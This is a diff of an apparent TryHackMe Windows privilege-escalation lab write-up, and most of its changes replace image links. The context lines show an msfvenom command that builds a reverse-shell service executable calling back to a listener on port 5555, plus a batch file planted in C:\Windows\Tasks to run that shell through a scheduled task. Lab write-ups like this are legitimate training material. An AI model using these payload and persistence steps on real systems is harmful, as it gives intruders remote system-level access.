@@ -111,7 +111,8 @@ Copied the `svc.exe` binary from an RDP-redirected folder (`\\TSCLIENT\_share`) 
 
 Got reverse shell then get flags
 
-![image.png](Jr%20Pen%2013%207%20Windows%20Jump/image%2012.png)
+<img width="494" height="454" alt="image 12" src="https://github.com/user-attachments/assets/724fe39c-2df9-4f54-8ffe-5985d3900b41" />
+
 
 > What are the contents of `flag4.txt`?
 > 
@@ -120,9 +121,10 @@ THM{t4sk_wr1t3_t0_SYST3M}
 
 From reverseshell 
 
-![image.png](Jr%20Pen%2013%207%20Windows%20Jump/image%2013.png)
+<img width="476" height="160" alt="image 13" src="https://github.com/user-attachments/assets/3ae261ba-2949-4643-ace9-ca1800d61426" />
 
-![image.png](Jr%20Pen%2013%207%20Windows%20Jump/image%2014.png)
+<img width="476" height="145" alt="image 14" src="https://github.com/user-attachments/assets/71d1e117-cc5e-4cf8-b417-e481c416e70f" />
+
 
 Now created another msfvenom from port 5555
 
@@ -130,7 +132,8 @@ Now created another msfvenom from port 5555
 root@ip-10-113-91-32:~/share# msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.113.91.32 LPORT=5555 -f exe-service -o svc.exe
 ```
 
-![image.png](Jr%20Pen%2013%207%20Windows%20Jump/image%2015.png)
+<img width="647" height="112" alt="image 15" src="https://github.com/user-attachments/assets/3cebd8e3-5c4c-439f-8d7d-e7aea0563d72" />
+
 
 Used `certutil` to copy the shell binary to the task directory."
 
@@ -144,6 +147,7 @@ cmd /c “echo C:\Windows\Tasks\shell.exe > C:\Windows\Tasks\cleanup.bat”
 
 Created a batch script (`cleanup.bat`) containing a single line (`C:\Windows\Tasks\shell.exe`), often used to trigger a malicious executable when a scheduled task or service runs the batch file.
 
-![image.png](Jr%20Pen%2013%207%20Windows%20Jump/image%2016.png)
+<img width="323" height="65" alt="image 16" src="https://github.com/user-attachments/assets/1a105391-56c1-4c2b-af19-7538ae7f3c74" />
 
-![image.png](Jr%20Pen%2013%207%20Windows%20Jump/image%2017.png)
+<img width="440" height="252" alt="image 17" src="https://github.com/user-attachments/assets/472561da-4337-4fce-a9e9-57b9582b1576" />
+
